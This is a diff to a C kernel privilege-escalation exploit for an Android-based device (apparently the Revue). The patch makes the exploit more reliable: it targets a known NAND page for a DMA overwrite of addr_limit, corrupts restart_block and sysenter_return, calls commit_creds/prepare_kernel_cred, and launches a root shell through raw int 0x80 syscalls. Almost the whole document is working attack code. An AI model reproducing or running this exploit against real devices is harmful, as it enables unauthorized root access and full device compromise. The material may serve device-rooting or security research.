@@ -4,6 +4,13 @@
  *
  * Dan Rosenberg (dan.j.rosenberg@gmail.com)
  *
+ * Fixed by Joseph Telaak:
+ *  - Clear only stale/disabled IRQ bits before DMA (originals blocked DMA_DONE)
+ *  - Poll for DMA_DONE instead of a fixed spin loop
+ *  - All post-DMA syscalls via int 0x80 (DMA corrupts sysenter_return)
+ *  - Warm page cache before exploit (mlockall fails on Android's RLIMIT_MEMLOCK)
+ *  - Read vdso from /proc/self/auxv instead of parsing /proc/self/maps
+ *  - Target a known-erased NAND page (single DMA only; repeated access crashes)
  */
 
 #define _GNU_SOURCE
@@ -16,6 +23,7 @@
 #include <limits.h>
 #include <errno.h>
 #include <syscall.h>
+#include <sys/mman.h>
 
 /* Offset from base of thread_info to addr_limit variable */
 #define LIMIT_OFFSET 24
@@ -29,12 +37,28 @@
 /* Offset in vdso to sysenter return address */
 #define VDSO_OFFSET 0x424
 
+/*
+ * NAND page whose first 4 bytes are >= 0x80000000.  An erased page
+ * (all 0xFF) is ideal: addr_limit becomes 0xFFFFFFFF.
+ *
+ * Find candidates with scan-test (in this repo) and set the value here.
+ * The page must be stable across reboots (erased pages are, since NAND
+ * reads don't modify flash).
+ */
+#define TARGET_PAGE 0x268c
+
 typedef int __attribute__((regparm(3))) (* _commit_creds)(unsigned long cred);
 typedef unsigned long __attribute__((regparm(3))) (* _prepare_kernel_cred)(unsigned long cred);
 _commit_creds commit_creds;
 _prepare_kernel_cred prepare_kernel_cred;
 
 int fds[2];
+
+/* Forward declarations */
+int fake_sys(int sys, int arg1, int arg2, int arg3);
+int clobber(unsigned long addr, unsigned int pageno);
+int setup(void);
+unsigned long get_kstack(void);
 
 /* simple payload */
 static int __attribute__((regparm(3))) getroot()
@@ -92,6 +116,11 @@ int fake_sys(int sys, int arg1, int arg2, int arg3)
 
 }
 
+static void safe_write(const char *s, int len)
+{
+	fake_sys(__NR_write, 1, (int)s, len);
+}
+
 int getprivs(unsigned long kstack, unsigned long vdso)
 {
 
@@ -106,55 +135,93 @@ int getprivs(unsigned long kstack, unsigned long vdso)
 
 	/* Overwrite restart_block and sysenter_return function
 	 * pointers */
-	fake_sys(__NR_write, fds[1], (int)&vals, 36);
-	fake_sys(__NR_read, fds[0], (int)target, 36);
+	int wret, rret;
+	wret = fake_sys(__NR_write, fds[1], (int)&vals, 36);
+	rret = fake_sys(__NR_read, fds[0], (int)target, 36);
 
-	printf("[+] Overwrote restart_block with %p\n", &getroot);
+	if (rret != 36) {
+		safe_write("[-] pipe read failed\n", 21);
+		return -1;
+	}
 
-	syscall(__NR_restart_syscall, 0, 0);
+	safe_write("[+] restart_block overwritten\n", 30);
 
-	printf("[*] Survived restart syscall.\n");
+	fake_sys(__NR_restart_syscall, 0, 0, 0);
+
+	safe_write("[*] survived restart\n", 21);
 
 	return 0;
 
 }
 
+static void warm_page_cache(void)
+{
+	int fd = open("/proc/self/exe", O_RDONLY);
+	if (fd >= 0) {
+		char waste[4096];
+		while (read(fd, waste, 4096) > 0) {}
+		close(fd);
+	}
+}
+
+static unsigned long resolve_vdso(void)
+{
+	int fd;
+	unsigned long auxv[2];
+	unsigned long base = 0;
+
+	fd = open("/proc/self/auxv", O_RDONLY);
+	if (fd < 0)
+		return 0;
+
+	while (read(fd, auxv, 8) == 8) {
+		if (auxv[0] == 33) { /* AT_SYSINFO_EHDR */
+			base = auxv[1];
+			break;
+		}
+		if (auxv[0] == 32) /* AT_SYSINFO (fallback) */
+			base = auxv[1] & ~0xFFF;
+		if (auxv[0] == 0)
+			break;
+	}
+	close(fd);
+	return base;
+}
+
 int main(int argc, char * argv[])
 {
 
-	int ret, i;
-	unsigned long phys, kstack, vdso, dummy;
-	unsigned long *ptr;
-	FILE *maps;
-	char buf[256];
+	int ret;
+	unsigned long phys, kstack, vdso;
+
+	/*
+	 * On the Revue, mlockall fails (RLIMIT_MEMLOCK ~64 KB, binary
+	 * ~1 MB).  Instead, read our own binary to populate the page
+	 * cache so no code page faults hit the NAND during the exploit.
+	 * Re-warm after the settle delay in case the kernel evicted
+	 * pages under memory pressure.
+	 */
+	mlockall(MCL_CURRENT | MCL_FUTURE);
+	warm_page_cache();
+
+	printf("[*] Waiting for NAND settle...\n");
+	fflush(stdout);
+	sleep(20);
+
+	warm_page_cache();
 
 	/* Resolve kernel symbols */
 	commit_creds = (_commit_creds)get_kernel_addr("commit_creds");
 	prepare_kernel_cred = (_prepare_kernel_cred)get_kernel_addr("prepare_kernel_cred");
 
-	maps = fopen("/proc/self/maps", "r");
-	if (!maps) {
-		printf("[-] Failed to open maps file.\n");
-		return -1;
-	}
-
-	vdso = 0;
-
-	while(fgets(buf, 256, maps) != NULL) {
-                if (strstr(buf, "vdso")) {
-                        sscanf(buf, "%lx-%lx", &vdso, &dummy);
-                        break;
-                }
-        }
-
-	fclose(maps);
-
+	vdso = resolve_vdso();
 	if (!vdso) {
 		printf("[-] Failed to resolve vdso.\n");
 		return -1;
 	}
 
 	printf("[*] Resolved vdso to %lx\n", vdso);
+	fflush(stdout);
 
 	vdso += VDSO_OFFSET;
 
@@ -169,37 +236,43 @@ int main(int argc, char * argv[])
 	/* Get our kernel stack base address using libkstack */
 	kstack = get_kstack();
 	printf("[*] Kernel stack found at: %lx\n", kstack);
+	fflush(stdout);
 
 	phys = kstack - PAGE_OFFSET + LIMIT_OFFSET;
 
 	printf("[*] Clobbering physical address %lx\n", phys);
+	fflush(stdout);
+
+	/* Allocate pipe BEFORE clobber (libc functions use SYSENTER
+	 * which dies after clobber corrupts sysenter_return) */
 	pipe(fds);
 
-	clobber(phys, rand() % 0x10000);
+	clobber(phys, TARGET_PAGE);
 
-	/* Spin for a bit to burn some time to let the DMA complete */
-	for (i = 0; i < 0x7fffffff; i++) {
-		i += 5;
-		i -= 5;
-	}
+	/* ALL output and syscalls from here use int 0x80 only */
 
-	/* Get root */
 	ret = getprivs(kstack, vdso);
 
-	if (!getuid()) {
+	int uid = fake_sys(__NR_getuid32, 0, 0, 0);
 
-		printf("[+] Got root!\n");
+	if (uid == 0) {
+		safe_write("[+] Got root!\n", 14);
 
-		/* This seems to help... */
-		sleep(5);
+		struct { long sec; long nsec; } ts = { 2, 0 };
+		fake_sys(__NR_nanosleep, (int)&ts, 0, 0);
 
-		execl("/system/bin/sh", "/system/bin/sh", NULL);
+		{
+			char *sh = "/system/bin/sh";
+			char *argvp[] = { sh, (char *)0 };
+			char *envp[] = { (char *)0 };
+			fake_sys(__NR_execve, (int)sh, (int)argvp, (int)envp);
+		}
 
-		/* Shouldn't reach this... */
-		printf("[-] Failed to spawn shell\n");
+		safe_write("[-] Failed to spawn shell\n", 26);
 	}
 
-	printf("[-] Failed to get root. Try again.\n");
+	safe_write("[-] Failed to get root.\n", 24);
+	fake_sys(__NR_exit, 1, 0, 0);
 
 	return 1;
 }
